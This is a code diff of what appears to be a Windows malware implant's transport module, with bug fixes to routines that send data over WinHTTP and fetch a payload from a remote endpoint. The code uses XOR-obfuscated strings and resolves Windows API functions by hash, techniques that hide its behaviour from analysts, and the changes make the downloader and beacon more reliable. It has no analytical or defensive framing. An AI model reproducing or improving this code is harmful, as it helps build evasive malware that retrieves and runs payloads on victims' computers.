@@ -2,7 +2,6 @@
 #include "Resolve.h"
 #include "Hashes.h"
 #include <winhttp.h>
-#include <stdio.h>
 
 #define xor_key 0x8F
 static void xor_decw(PWCHAR buf, SIZE_T len){
@@ -41,7 +40,7 @@ BOOL TransportSend(LPVOID Data, SIZE_T Size, PVOID* RecvData, PSIZE_T RecvSize){
     fn_Alloc   pAlloc   = (fn_Alloc)ResolveFuncH(k32, H_LocalAlloc);
     fn_ReAlloc pReAlloc = (fn_ReAlloc)ResolveFuncH(k32, H_LocalReAlloc);
 
-    if (!pOpen || !pConn || !pReq || !pSend || !pCloseH || !pAlloc)
+    if (!pOpen || !pConn || !pReq || !pSend || !pCloseH || !pAlloc || !pReadD || !pReAlloc)
         return FALSE;
 
     HINTERNET   hSession    = NULL;
@@ -76,7 +75,6 @@ BOOL TransportSend(LPVOID Data, SIZE_T Size, PVOID* RecvData, PSIZE_T RecvSize){
     }
 
     if (!pSend(hRequest, NULL, 0, Data, Size, Size, 0)){
-        g_TransportCfg.Secure = FALSE;
         goto cleanup;
     }
     if (RecvData && pRecv && pRecv(hRequest, NULL)){
@@ -89,6 +87,7 @@ BOOL TransportSend(LPVOID Data, SIZE_T Size, PVOID* RecvData, PSIZE_T RecvSize){
             else
                 resp = pReAlloc(resp, respSz + dwRead, LMEM_MOVEABLE | LMEM_ZEROINIT);
 
+            if (!resp) break;
             memcpy((PUCHAR)resp + respSz, tmp, dwRead);
             respSz += dwRead;
             memset(tmp, 0, sizeof(tmp));
@@ -183,7 +182,7 @@ PUCHAR FetchPayload(LPCWSTR Endpoint, PDWORD OutLen) {
     fn_Alloc  pAlloc = (fn_Alloc)ResolveFuncH(k32, H_LocalAlloc);
     fn_Free   pFree  = (fn_Free)ResolveFuncH(k32, H_LocalFree);
     fn_Sleep  pSleep = (fn_Sleep)ResolveFuncH(k32, H_Sleep);
-    fn_Tick   pTick  = ntdll ? (fn_Tick)ResolveFuncH(k32, H_GetTickCount) : NULL;
+    fn_Tick   pTick  = k32 ? (fn_Tick)ResolveFuncH(k32, H_GetTickCount) : NULL;
     fn_Rand   pRand  = ntdll ? (fn_Rand)ResolveFuncH(ntdll, H_RtlRandomEx) : NULL;
 
     if (!pOpen || !pConn || !pCloseH || !pAlloc || !pFree || !pSleep)
